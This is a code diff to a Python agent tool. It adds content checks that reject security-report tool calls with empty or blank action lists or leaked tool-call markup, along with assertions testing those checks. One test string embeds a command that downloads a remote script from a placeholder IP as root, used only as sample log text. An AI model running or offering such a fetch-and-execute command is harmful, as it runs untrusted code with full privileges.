@@ -77,15 +77,24 @@ def lookup_ip(ip: str) -> str:
 # Strict mode can't catch it: the call is schema-valid, the junk is inside a string.
 LEAKED_MARKUP = re.compile(r"</?(?:verdict|parameter|invoke|antml:\w+)\b")
 
+def report_problem(verdict: str, actions: list[str]) -> str | None:
+    """Content checks strict mode can't do. Returns what's wrong, or None if the report is usable."""
+    # Haiku has sent actions=[] with the list folded into the verdict; schema-valid, but the report says nothing to do.
+    if not actions or not all(a.strip() for a in actions):
+        return ("actions is empty or has a blank item; resend submit_report with every recommended action "
+                "as its own string (if nothing is needed, say so as one action)")
+    for field, text in [("verdict", verdict), *(("actions", a) for a in actions)]:
+        if m := LEAKED_MARKUP.search(text):
+            return f"{field} contains tool-call markup ({m.group()!r}); resend submit_report with plain text in every field"
+    return None
+
 @traceable(run_type="tool")
 def submit_report(verdict: str, severity: str, actions: list[str]) -> str:
     # return report of recommended actions report in json format:
     # {"verdict": ..., "severity": "LOW|MEDIUM|HIGH", "actions": [...]}
-    for field, text in [("verdict", verdict), *(("actions", a) for a in actions)]:
-        if LEAKED_MARKUP.search(text):
-            # raising sends an is_error tool_result back, so the model resends a clean report
-            raise ValueError(f"{field} contains tool-call markup ({LEAKED_MARKUP.search(text).group()!r}); "
-                             "resend submit_report with plain text in every field")
+    if problem := report_problem(verdict, actions):
+        # raising sends an is_error tool_result back, so the model resends a fixed report
+        raise ValueError(problem)
     report = {"verdict": verdict, "severity": severity, "actions": actions}
     return json.dumps(report, indent=2)
 
@@ -263,5 +272,9 @@ def run(question: str) -> str:
 if __name__ == "__main__":
     assert LEAKED_MARKUP.search('done.</verdict>\n<parameter name="severity">HIGH')
     assert not LEAKED_MARKUP.search("curl -s http://198.51.100.7/x.sh as root; severity <HIGH> per runbook")
+    assert "empty" in report_problem("db01 compromised", [])
+    assert "empty" in report_problem("db01 compromised", ["Block 198.51.100.7", "  "])
+    assert "markup" in report_problem("done.</verdict>", ["Block 198.51.100.7"])
+    assert report_problem("db01 compromised", ["Block 198.51.100.7"]) is None
     q = " ".join(sys.argv[1:]) or "Review last night's logs. Did anyone get in? What should we do?"
     print(run(q))
